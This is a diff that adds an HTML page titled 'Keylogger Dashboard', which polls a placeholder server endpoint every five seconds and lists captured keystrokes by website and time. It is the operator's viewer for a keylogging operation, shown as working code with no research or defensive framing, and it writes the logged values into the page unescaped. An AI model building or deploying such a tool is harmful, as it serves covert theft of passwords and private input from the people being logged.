@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Keylogger Dashboard</title>
+  <style>
+    body { font-family: Arial; background: #1e1e2e; color: #eee; padding: 20px; }
+    table { width: 100%; border-collapse: collapse; margin-top: 20px; }
+    th, td { border: 1px solid #444; padding: 8px; text-align: left; }
+    th { background: #2d2d44; }
+    h1 { color: #89b4fa; }
+  </style>
+</head>
+<body>
+  <h1>Keylogger Dashboard</h1>
+  <table id="logs">
+    <tr><th>ID</th><th>Website</th><th>Keys</th><th>Time</th></tr>
+  </table>
+
+  <script>
+    // If dashboard is hosted separately, point API_URL to your server
+    const API_URL = "https://yourserver.com/get_logs.php";
+
+    async function loadLogs() {
+      const res = await fetch(API_URL);
+      const data = await res.json();
+      const table = document.getElementById("logs");
+      table.innerHTML = "<tr><th>ID</th><th>Website</th><th>Keys</th><th>Time</th></tr>";
+      data.forEach(row => {
+        table.innerHTML += `<tr><td>${row.id}</td><td>${row.url}</td><td>${row.keys}</td><td>${row.created_at}</td></tr>`;
+      });
+    }
+    loadLogs();
+    setInterval(loadLogs, 5000);
+  </script>
+</body>
+</html>
